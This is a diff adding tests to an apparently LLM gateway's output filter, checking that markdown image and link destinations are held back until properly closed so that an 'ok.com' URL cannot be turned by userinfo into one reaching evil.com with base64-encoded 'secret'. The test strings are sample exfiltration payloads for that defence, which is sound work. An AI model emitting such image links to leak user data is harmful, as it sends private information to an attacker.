@@ -10,7 +10,7 @@ import pytest
 from agentsec.gateway import ConfigError, Gateway, UpstreamError
 from agentsec.gateway.holdback import Holdback, unclosed
 from agentsec.middleware.audit import MemorySink
-from agentsec.middleware.validators import OutputGuard
+from agentsec.middleware.validators import ExfilLinkValidator, OutputGuard
 from tests.test_gateway import USER, FakeUpstream, call, chat, write_config
 
 HOLDBACK = "output:\n  stream_mode: holdback\n  holdback_chars: 32\n"
@@ -445,3 +445,43 @@ def test_a_stream_exactly_at_the_size_cap_is_accepted(sse_server):
     body = b'data: {"a": 1}\r\rdata: [DONE]\r\r'
     replies["next"] = (200, body)
     assert list(http_stream_transport(_upstream(url), b"{}", 5, len(body))) == [{"a": 1}]
+
+
+# A destination holds balanced parentheses (cmark, markdown-it, _MD_DEST), and an image inside
+# alt text is still an image: the "(" after "]" is closed only by its own ")". Holding less
+# releases "https://ok.com:(a)" first, and its host is switched to evil.com later by userinfo.
+@pytest.mark.parametrize(
+    "opener",
+    [
+        "![a](https://ok.com:(a)",  # balanced parens inside the destination
+        "![a](https://ok.com:\\)",  # an escaped ")" does not close it
+        "![a](<https://ok.com:)",  # nor does one inside a pointy destination
+        "![![b](x)](https://ok.com:",  # the outer image of a nested one
+        "[![b](x)](https://ok.com:",  # a link around an image
+    ],
+)
+def test_a_destination_is_held_until_its_own_closing_paren(opener):
+    held = Holdback(OutputGuard([ExfilLinkValidator(["ok.com"])]), 256)
+    pieces = ["Here: " + opener, *["B" * 50] * 20, "@evil.com/c2VjcmV0>)", *[" x" * 50] * 8]
+    out = "".join(held.feed(p) for p in pieces)
+    assert "evil.com" not in out
+    assert held.buffering
+
+
+@pytest.mark.parametrize(
+    ("text", "cut"),
+    [
+        ("see ![a](u(v)w) then", len("see ![a](u(v)w) then")),
+        ("see ![a](u(v)w", 4),
+        ("see ![a](<u)> then", 4),
+        ("see ![a](<u)>) then", len("see ![a](<u)>) then")),
+        ("see ![a](u\\)", 4),
+        ("x ![![b](c)](d) y", len("x ![![b](c)](d) y")),
+        ("x ![![b](c)](d", 2),
+        ("x ![![b](c)", 2),
+        ("x [a [b](c) y", 2),
+        ("x [a\\](b(c) y", 2),
+    ],
+)
+def test_unclosed_matches_brackets_and_parens_as_cmark_does(text, cut):
+    assert unclosed(text, fence_open=False) == cut
